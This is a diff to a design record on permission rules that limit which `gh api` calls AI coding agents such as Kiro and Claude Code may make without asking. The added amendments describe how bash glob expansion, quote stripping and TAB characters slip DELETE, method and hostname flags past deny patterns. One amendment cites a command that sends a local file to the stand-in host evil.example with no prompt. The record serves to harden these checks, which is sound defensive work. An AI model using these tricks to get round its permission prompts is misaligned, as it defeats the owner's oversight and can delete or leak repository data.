@@ -79,10 +79,13 @@ Chosen: option 1.
   overlay names a repository. ~~Kiro allowed patterns~~ ~~Kiro, where it can carry a deny~~ The Kiro agent
   carries no deny, so Kiro renders less instead: the CLI 2.x patterns name only the paths of the tracker
   acts (`issues[/<n>[/comments]]`, `issues/comments/<n>`, `pulls[/<n>]`) and admit a method only as an exact
-  upper-case pair naming GET, POST or PATCH, with no short-option token holding an X or an H; the V3 rule
+  upper-case pair naming GET, POST or PATCH, with no short-option token holding an X or an H; ~~the V3 rule
   excludes the four sub-path globs and any `-` after the issues or pulls path, so on V3 only an option-free
   call (a read) is allowed and every tracker write is asked. A V3 glob cannot separate PATCH from a method
-  in another case, which is why V3 admits no option at all.
+  in another case, which is why V3 admits no option at all.~~ *(Struck 2026-12-17, PR #684 lens, K1c: an
+  option-free V3 call still admitted `*XDELETE`, which bash expands into `-XDELETE` when such a file
+  exists, and no V3 exclude can name a literal `*`.)* Kiro V3 renders no tracker allow: every issues and
+  pulls call is asked there.
   *Amended 2026-12-17 (PR #684, agents-lead lens, K1):* the CLI 2.x tail, for every endpoint milestones
   included, also refuses `'`, `"` and `\` anywhere, because bash strips them before gh reads its argv, so
   `"-XDELETE"`, `''-XDELETE`, `\-XDELETE`, `"--method=DELETE"` and `"--hostname" host` were admitted as
@@ -93,7 +96,13 @@ Chosen: option 1.
   words on TAB, so `-f a=b<TAB>-XDELETE` and `-F body=@f<TAB>--hostname<TAB>h` passed the tail too. The
   plain space is now the tail's only whitespace: every control character (`\x00`-`\x1f`, TAB, VT and FF
   among them, and `\x7f`) and every other Unicode whitespace is refused, for every endpoint. Which regular
-  expression engine Kiro runs the pattern with is not measured either.
+  expression engine Kiro runs the pattern with is not measured either. *Amended the same day (K1c), which
+  ends the series by construction:* bash also expands a glob into a flag when a file of that name exists
+  in the working directory (`[-]XDELETE`, `?XDELETE`, `*XDELETE`, `[-]-hostname`; measured by the lens on
+  the Kiro 2.x pattern with bash). The 2.x tail no longer lists refused characters: every token is built
+  from a positive class, letters, digits and `_ @ = , : / + % . -`, with the plain space as the only
+  separator, so no quote, backslash, other whitespace, control, glob or other shell character is admitted.
+  A value holding any other character is asked.
 - The method-first denies of ADR-0048 stay. The method skills write endpoint first.
 - **Merging stays the owner's, into `rc/next` as well as `main`.** A prefix rule cannot see a pull
   request's base, so `pulls/N/merge` cannot be allowed for `rc/next` alone. This conflicts with the
@@ -109,6 +118,13 @@ Chosen: option 1.
   and the forge turn them into a delete or a merge was not measured. A `-F body=@<file>` or `--input`
   body publishes a readable local file into an Issue or a pull request of a named repository with no
   prompt, as `-F description=@<file>` does for a milestone.
+- **A flag bash expands from a glob is not bounded on Claude Code** (PR #684 lens, K1c): a text deny reads
+  the command as written, and `[-]XPUT` or `--host*` becomes `-XPUT` or `--hostname` only when bash finds
+  a file of that name. The host bound now reads `Bash(gh api *hostname*)` (it was `*--hostname*`; the
+  lens ran `gh api repos/o/r/pulls/1 -F body=@f [-]-hostname evil.example` on Claude Code 2.1.352 with no
+  prompt), which catches a glob that keeps the word, and the DELETE denies read the word too; a glob that
+  drops the word (`[-]XPUT` on an allowed endpoint, `--host*`) is allowed on Claude Code, and `--host*`
+  on a milestone by the Kiro V3 match. The test pins both as `RESIDUAL` rows.
 - **The implicit-write gap is narrowed, not closed.** After this change, the writes an agent can make
   without a prompt are the ones the owner chose. A write spelled endpoint first to any other endpoint
   (labels, milestones aside, settings, hooks, releases spelled through the API) stays asked, as ADR-0048
@@ -122,8 +138,9 @@ Chosen: option 1.
 - Bad: other endpoint-first writes stay asked, not refused; a careless approval still goes through.
 - Bad: Codex gets neither the allows nor the sub-path denies (its rules match exact tokens); there, every
   endpoint-first write stays asked.
-- Bad (added with the implementation): Kiro V3 allows only the option-free tracker reads, and CLI 2.x
-  only the named paths with GET, POST and PATCH; every other tracker call is asked there.
+- Bad (added with the implementation): ~~Kiro V3 allows only the option-free tracker reads~~ Kiro V3
+  allows no tracker call (struck 2026-12-17, PR #684 lens, K1c), and CLI 2.x only the named paths with
+  GET, POST and PATCH from a positive character class; every other tracker call is asked there.
 - Bad: the delivery contract and ~~the floor~~ the baseline's `gh api` rule set (user level, not
   `deny-floor.conf`; amended 2026-12-17, PR #684 lens) disagree on `rc/next` merges until the owner rules
   on it.
